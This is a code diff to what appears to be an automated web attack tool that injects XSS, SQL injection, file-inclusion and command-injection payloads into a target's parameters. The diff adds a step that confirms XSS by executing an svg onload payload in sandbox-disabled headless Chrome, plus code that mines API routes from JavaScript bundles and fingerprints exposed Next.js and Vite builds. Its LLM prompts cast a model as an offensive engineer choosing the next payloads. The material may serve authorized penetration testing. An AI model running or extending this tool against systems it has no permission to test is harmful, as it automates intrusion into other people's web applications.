@@ -73,12 +73,12 @@ class _NoRedirect(urllib.request.HTTPRedirectHandler):
 _OPENER = urllib.request.build_opener(_NoRedirect)
 
 
-def http(url: str, timeout: float = 12.0, follow: bool = True):
+def http(url: str, timeout: float = 12.0, follow: bool = True, maxb: int = 400_000):
     req = urllib.request.Request(url, headers={"User-Agent": UA})
     op = _OPENER if not follow else urllib.request.urlopen
     try:
         with (op(req, timeout=timeout) if follow else op.open(req, timeout=timeout)) as r:
-            body = r.read(400_000)
+            body = r.read(maxb)
             return {
                 "status": r.status,
                 "headers": {k.lower(): v for k, v in r.getheaders()},
@@ -495,6 +495,8 @@ def lib_main(argv):
     fc.add_argument("--limit", type=int, default=3, help="max params to probe (default 3)")
     fc.add_argument("--param", help="force a single param name instead of discovering")
     fc.add_argument("--no-llm", action="store_true", help="verdicts only, skip model plan")
+    fc.add_argument("--exec", action="store_true",
+                    help="promote fire/maybe to exec when the payload runs in headless DOM")
     fc.add_argument("--model", default=MODEL)
     fc.add_argument("--json", help="dump fire evidence JSON here")
 
@@ -658,6 +660,8 @@ def lib_main(argv):
                         verdict, why = "maybe", "reflected but encoded/transformed"
                     else:
                         verdict, why = "no", f"status={r['status']} len={r['len']}"
+                if a.exec and verdict in ("fire", "maybe") and marker and exec_check(inj, marker):
+                    verdict, why = "exec", f"{why} + executed in headless DOM"
                 results.append({"payload_id": pl["id"], "name": pl["name"], "kind": pl["kind"],
                                 "param": name, "url": inj, "verdict": verdict, "why": why})
                 vcon.execute("INSERT INTO verifications(ts,target,kind,param,probe,verdict,evidence,payload_id)"
@@ -665,10 +669,10 @@ def lib_main(argv):
                              (ts, host, pl["kind"], name, inj, verdict,
                               f"{why} :: {_snippet(rb)}"[:400], pl["id"]))
                 vcon.commit()
-                icon = {"fire": "FIRE", "maybe": "MAYB", "no": "no  "}[verdict]
+                icon = {"fire": "FIRE", "maybe": "MAYB", "no": "no  ", "exec": "EXEC"}[verdict]
                 print(f"  [{icon}] #{pl['id']} {pl['name']:<28} {name:<12} {why}", file=sys.stderr)
 
-        fired = sum(1 for x in results if x["verdict"] == "fire")
+        fired = sum(1 for x in results if x["verdict"] in ("fire", "exec"))
         print(f"[fire] {fired}/{len(results)} fired across {len(rows)} payload(s)", file=sys.stderr)
 
         if a.json:
@@ -981,6 +985,46 @@ def set_param(url, name, value):
     return urllib.parse.urlunsplit(pr._replace(query=urllib.parse.urlencode(qs)))
 
 
+# ------------------------------------------------------------------ exec lane
+CHROME_PATH = None
+
+
+def chrome_bin():
+    global CHROME_PATH
+    if CHROME_PATH is None:
+        CHROME_PATH = which("chromium-browser", "chromium", "google-chrome",
+                            "google-chrome-stable") or ""
+    return CHROME_PATH
+
+
+def exec_payload(token):
+    return (f"<svg onload=\"document.documentElement"
+            f".setAttribute('data-offsec-exec','{token}')\"></svg>")
+
+
+def chrome_dom(url, timeout=30):
+    b = chrome_bin()
+    if not b:
+        return ""
+    cmd = [b, "--headless=new", "--disable-gpu", "--no-sandbox",
+           "--disable-dev-shm-usage", "--no-first-run",
+           "--virtual-time-budget=4000", "--timeout=15000",
+           "--dump-dom", url]
+    try:
+        p = subprocess.run(cmd, capture_output=True, text=True,
+                           errors="replace", timeout=timeout)
+        return p.stdout or ""
+    except Exception:
+        return ""
+
+
+def exec_check(url, token):
+    """True when the payload actually EXECUTED in the headless DOM."""
+    dom = chrome_dom(url)
+    return (f"data-offsec-exec=\"{token}\"" in dom
+            or f"data-offsec-exec='{token}'" in dom)
+
+
 def _snippet(body, token=None, width=120):
     s = re.sub(r"\s+", " ", body)
     if token and token in s:
@@ -1056,7 +1100,7 @@ ORACLES = {"xss": oracle_xss, "sqli": oracle_sqli, "lfi": oracle_lfi,
 
 
 def verify(url, kinds=("xss", "sqli", "lfi", "rce"), limit=3, param_extra=None,
-           quick=False, model=MODEL, no_llm=False, do_save=True):
+           quick=False, model=MODEL, no_llm=False, do_save=True, exec_on=True):
     p = urllib.parse.urlparse(url if "://" in url else "https://" + url)
     host = p.netloc.split(":")[0]
     ev = recon(url, quick)
@@ -1066,10 +1110,15 @@ def verify(url, kinds=("xss", "sqli", "lfi", "rce"), limit=3, param_extra=None,
     results = []
     ts = dt.datetime.now().isoformat(timespec="seconds")
 
+    xss_family = {"xss", "bypass", "encoded"}
     for kind in kinds:
         oracle = ORACLES.get(kind, oracle_reflect)
         for name, probe_url in params[:limit]:
             verdict, evidence, why = oracle(probe_url, name, token)
+            if verdict in ("fire", "maybe") and kind in xss_family and exec_on and chrome_bin():
+                ex_url = set_param(probe_url, name, exec_payload(token))
+                if exec_check(ex_url, token):
+                    verdict, why = "exec", f"{why} + executed in headless DOM"
             if verdict == "no":
                 continue
             results.append({"kind": kind, "param": name, "url": probe_url,
@@ -1082,6 +1131,11 @@ def verify(url, kinds=("xss", "sqli", "lfi", "rce"), limit=3, param_extra=None,
 
     if not results:
         print("[verify] nothing fired — try --limit or more params", file=sys.stderr)
+        shell = catchall_len(url)
+        if shell:
+            print(f"[verify] catch-all shell (len={shell}) detected: GET oracle is blind "
+                  f"on this SPA — point --param at a real API route, or fire --exec",
+                  file=sys.stderr)
     if no_llm or not do_save:
         return ev, results
     prompt = VERIFY_PROMPT.format(host=host, token=token,
@@ -1101,8 +1155,8 @@ def verify(url, kinds=("xss", "sqli", "lfi", "rce"), limit=3, param_extra=None,
 
 VERIFY_SYSTEM = """You are a senior offensive security engineer verifying exploitability.
 You are given recon evidence and the result of firing oracle probes at real parameters.
-A probe "fire" means the injection point is real; "maybe" means context-dependent;
-"no" means the probe was absorbed.
+A probe "exec" means confirmed executed in a headless DOM (strongest); "fire" means
+reflected/evaluated server-side; "maybe" means context-dependent; "no" means absorbed.
 Rules:
 - Trust the probes over the scanner. Say which parameter is the real entry point.
 - For each firing point, name the concrete payload family to try next and why.
@@ -1120,7 +1174,8 @@ VERIFY_PROMPT = ("TARGET: {host}\nPROBE TOKEN: {token}\n\n"
 FIRE_SYSTEM = """You are a senior offensive security engineer reporting a payload-firing run.
 You are given the result of injecting library payloads at a target's real parameters.
 Each row has: payload id/name/kind, the param it hit, the injected URL, a verdict
-(fire = reflected/evaluated, maybe = transformed/encoded, no = absorbed), and why.
+(exec = executed in headless DOM, fire = reflected/evaluated, maybe = transformed/
+encoded, no = absorbed), and why.
 Rules:
 - Trust the fire verdicts. Name which payload x param actually landed.
 - For "maybe", say what transform blocked it (encoding, CSP, sanitiser) and the fix.
@@ -1148,6 +1203,7 @@ def verify_main(argv):
     ap.add_argument("--quick", action="store_true")
     ap.add_argument("--model", default=MODEL)
     ap.add_argument("--no-llm", action="store_true")
+    ap.add_argument("--no-exec", action="store_true", help="skip headless-DOM execution check")
     ap.add_argument("--history", action="store_true", help="print past verifications and exit")
     a = ap.parse_args(argv)
 
@@ -1167,7 +1223,7 @@ def verify_main(argv):
 
     ev, results = verify(a.url, tuple(k.strip() for k in a.kinds.split(",") if k.strip()),
                          limit=a.limit, param_extra=a.param, quick=a.quick,
-                         model=a.model, no_llm=a.no_llm)
+                         model=a.model, no_llm=a.no_llm, exec_on=not a.no_exec)
     if a.no_llm:
         print(json.dumps({"recon": ev, "verifications": results}, indent=1, ensure_ascii=False))
 
@@ -1197,10 +1253,14 @@ def is_wordpress(root, ev):
 
 
 def catchall_len(root):
-    """Body length of an obviously-nonexistent path — SPAs answer with their shell."""
+    """Body length of an obviously-nonexistent path — SPAs answer with their shell.
+
+    Accepts any <500 status with a body: Next.js serves a 404 page (not a 200
+    catch-all), nginx/Vite serve the SPA shell as 200. Both are 'the shell'.
+    """
     r = http(root + "/offsec-nope-" + hashlib.md5(str(time.time()).encode()).hexdigest()[:8],
              follow=False)
-    return r["len"] if r["status"] == 200 else None
+    return r["len"] if r["status"] < 500 and r["body"] else None
 
 
 def wp_battery(root):
@@ -1404,6 +1464,46 @@ def vibe_battery(root, ev):
                 f"6 rapid POSTs -> {codes}", "/login")
         else:
             add("login-throttle", "maybe", f"6 rapid POSTs all {codes[0]} — no throttle", "/login")
+
+    # 10. API surface mined from JS chunks (vibe apps hide routes in bundles;
+    #     minified code often stores paths WITHOUT the /api prefix and prepends
+    #     a base at runtime, so mine quoted route-shaped strings too)
+    api_routes = set()
+    base_hit = False
+    for s in scripts:
+        u = urllib.parse.urljoin(root, s)
+        rr = http(u, maxb=2_000_000)
+        if not rr["len"]:
+            continue
+        t = _txt(rr, 2_000_000)
+        for m in re.findall(r"/api/[A-Za-z0-9_./-]{2,60}", t):
+            r2 = m.rstrip("/")
+            if r2.count("/") >= 2:
+                api_routes.add(r2)
+        if re.search(r"[\"']/api[\"']|baseURL", t):
+            base_hit = True
+            for m in re.findall(r"[\"'](/[a-z0-9_-]+(?:/[a-z0-9_-]+){0,3})[\"']", t):
+                if not m.startswith(("/assets", "/_next", "/static", "/images",
+                                     "/favicon", "/src", "/node_modules")):
+                    api_routes.add(m)
+    if api_routes:
+        add("bundle-surface", "fire",
+            f"{len(api_routes)} routes mined from chunks (api base: "
+            f"{'yes' if base_hit else 'no'}): {sorted(api_routes)[:8]}", "")
+
+    # 11. framework fingerprints the vibe-coder forgot to hide
+    nd = _txt(http(root))
+    hits = []
+    m = re.search(r"\"buildId\":\"([^\"]+)\"", nd)
+    if m:
+        hits.append(f"buildId={m.group(1)[:24]}")
+    if "__NEXT_DATA__" in nd:
+        hits.append("__NEXT_DATA__ exposed")
+    if hits:
+        add("next-exposed", "fire", " · ".join(hits), "/")
+    rv = http(root + "/@vite/client", follow=False)
+    if rv["status"] == 200 and not_shell(rv):
+        add("vite-dev-exposed", "fire", "vite dev client served (dev build in prod?)", "/@vite/client")
     return out
 
 
